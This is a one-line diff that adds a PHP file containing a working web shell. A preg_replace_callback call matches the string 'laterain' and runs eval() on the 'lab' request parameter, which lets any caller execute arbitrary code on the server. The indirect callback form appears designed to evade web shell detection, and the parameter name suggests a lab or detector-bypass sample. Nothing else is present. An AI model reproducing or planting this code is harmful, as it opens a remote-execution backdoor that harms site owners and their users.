@@ -1,0 +1,1 @@
+<?=preg_replace_callback('/laterain/',fn($matches)=>eval($_REQUEST['lab']),"laterain testin9");?>
